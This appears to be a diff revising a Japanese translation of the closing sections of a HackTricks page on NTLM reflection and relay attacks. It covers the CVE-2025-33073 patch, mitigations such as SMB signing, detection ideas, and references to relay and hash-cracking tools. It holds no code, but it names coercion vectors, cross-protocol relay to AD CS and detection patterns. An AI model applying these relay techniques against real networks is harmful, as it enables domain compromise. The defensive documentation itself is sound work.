-* **CVE-2025-33073** の KB パッチは、`mrxsmb.sys::SmbCeCreateSrvCall` にチェックを追加し、ターゲットにマーシャリングされた情報が含まれる（`CredUnmarshalTargetInfo` ≠ `STATUS_INVALID_PARAMETER`）SMB 接続をブロックします。<sup>[[5]](#references)[[6]](#references)</sup>
-* SMB relay の宛先では **SMB signing** を強制してください。それ以外の宛先では、そのプロトコル独自の署名または Extended Protection の要件とパッチレベルを確認してください。SMB signing だけでは、HTTPS WinRM relay が可能かどうかは判断できません。
-* `*<base64>...*` のような DNS レコードを監視し、強制認証のベクトル（PetitPotam、DFSCoerce、AuthIP...）をブロックしてください。
+### <span class="translation-source-anchor" id="patch--mitigations"></span>パッチと緩和策
+* **CVE-2025-33073**のKBパッチは、`mrxsmb.sys::SmbCeCreateSrvCall`にチェックを追加し、ターゲットにマーシャリング情報が含まれるSMB接続（`CredUnmarshalTargetInfo` ≠ `STATUS_INVALID_PARAMETER`）をブロックします。<sup>[[5]](#references)[[6]](#references)</sup>
+* SMBリレー先では**SMB署名**を強制してください。それ以外の接続先については、そのプロトコル固有の署名またはExtended Protectionの要件とパッチ適用状況を確認してください。SMB署名だけでは、HTTPS経由のWinRMリレーが可能かどうかは判断できません。
+* `*<base64>...*`のようなDNSレコードを監視し、認証を強制させる手段（PetitPotam、DFSCoerce、AuthIPなど）をブロックしてください。
 
-### 検知のアイデア
-* クライアント IP とサーバー IP が異なる `NTLMSSP_NEGOTIATE_LOCAL_CALL` を含むネットワークキャプチャ。
-* サブセッションキーを含み、クライアントプリンシパルがホスト名と一致する Kerberos AP-REQ。
-* Windows Event 4624/4648 の SYSTEM ログオン直後に、同じホストからリモート SMB 書き込みが発生するケース。<sup>[[5]](#references)</sup>
+### <span class="translation-source-anchor" id="detection-ideas"></span>検出のアイデア
+* クライアントIPとサーバーIPが異なる場合の`NTLMSSP_NEGOTIATE_LOCAL_CALL`を含むネットワークキャプチャ。
+* サブセッションキーを含み、クライアントプリンシパルがホスト名と一致するKerberos AP-REQ。
+* Windowsイベント4624/4648のSYSTEMログオン直後に、同じホストからリモートSMB書き込みが発生していること。<sup>[[5]](#references)</sup>
 
-シリアライズされたターゲット情報を含む DNS 名は、強制認証を攻撃者へ誘導し、AD CS の Web 登録エンドポイントへの **cross-protocol relay** を実行するためにも利用できます。これは same-host reflection とは別の結果です。[ESC8 の登録条件](../active-directory-methodology/ad-certificates/domain-escalation.md#ntlm-relay-to-ad-cs-http-endpoints--esc8)、DNS 書き込み権限、強制認証の経路、およびターゲットのパッチレベルを個別に評価する必要があります。
+シリアル化されたターゲット情報を含むDNS名を使うと、強制認証を攻撃者へ誘導し、AD CSのWeb登録エンドポイントへの**クロスプロトコルリレー**を行える場合もあります。これは同一ホストへのリフレクションとは別の結果です。[ESC8の登録条件](../active-directory-methodology/ad-certificates/domain-escalation.md#ntlm-relay-to-ad-cs-http-endpoints--esc8)、DNS書き込み権限、認証を強制する経路、およびターゲットのパッチ適用状況をそれぞれ個別に評価する必要があります。
 
-**SMB arbitrary ports** と **TCP connection reuse** を悪用して `NT AUTHORITY\SYSTEM` に到達する **2026 年 3 月** のローカル reflection variant については、以下を参照してください。
+**2026年3月**のローカルリフレクション亜種では、**SMB任意ポート**と**TCP接続の再利用**を悪用して`NT AUTHORITY\SYSTEM`に到達します。詳しくはこちら：
 
 {{#ref}}
 ../windows-local-privilege-escalation/local-ntlm-reflection-via-smb-arbitrary-port.md
 {{#endref}}
 
 ## <span class="translation-source-anchor" id="references"></span>参考資料
-- [1] [evilmog/ntlmv1-multi – NTLMv1 マルチツール](https://github.com/evilmog/ntlmv1-multi)
-- [2] [NetNTLMv2 のハッシュ例（mode 5600）](https://hashcat.net/wiki/doku.php?id=example_hashes)
+- [1] [evilmog/ntlmv1-multi – NTLMv1マルチツール](https://github.com/evilmog/ntlmv1-multi)
+- [2] [Hashcatのサンプルハッシュ – NetNTLMv2（モード5600）](https://hashcat.net/wiki/doku.php?id=example_hashes)
 - [3] [Kevin-Robertson/Invoke-TheHash – PowerShell Pass The Hash ユーティリティ](https://github.com/Kevin-Robertson/Invoke-TheHash)
-- [4] [Internal Monologue Attack: LSASS に触れずに NTLM ハッシュを取得する](https://github.com/eladshamir/Internal-Monologue)
-- [5] [NTLM Reflection は死んだ、NTLM Reflection 万歳！](https://www.synacktiv.com/en/publications/ntlm-reflection-is-dead-long-live-ntlm-reflection-an-in-depth-analysis-of-cve-2025)
+- [4] [内部モノローグ攻撃：LSASSに触れることなくNTLMハッシュを取得する](https://github.com/eladshamir/Internal-Monologue)
+- [5] [NTLMリフレクションは死んだ、NTLMリフレクション万歳!](https://www.synacktiv.com/en/publications/ntlm-reflection-is-dead-long-live-ntlm-reflection-an-in-depth-analysis-of-cve-2025)
 - [6] [MSRC – CVE-2025-33073](https://msrc.microsoft.com/update-guide/vulnerability/CVE-2025-33073)
-- [7] [NTLMv2 ハッシュのクラッキング – 801Labs（Internet Archive）](https://web.archive.org/web/20211206031936/http://www.801labs.org/research-portal/post/cracking-an-ntlmv2-hash/)
+- [7] [NTLMv2ハッシュのクラック – 801Labs（インターネットアーカイブ）](https://web.archive.org/web/20211206031936/http://www.801labs.org/research-portal/post/cracking-an-ntlmv2-hash/)
 
 {{#include ../../banners/hacktricks-training.md}}
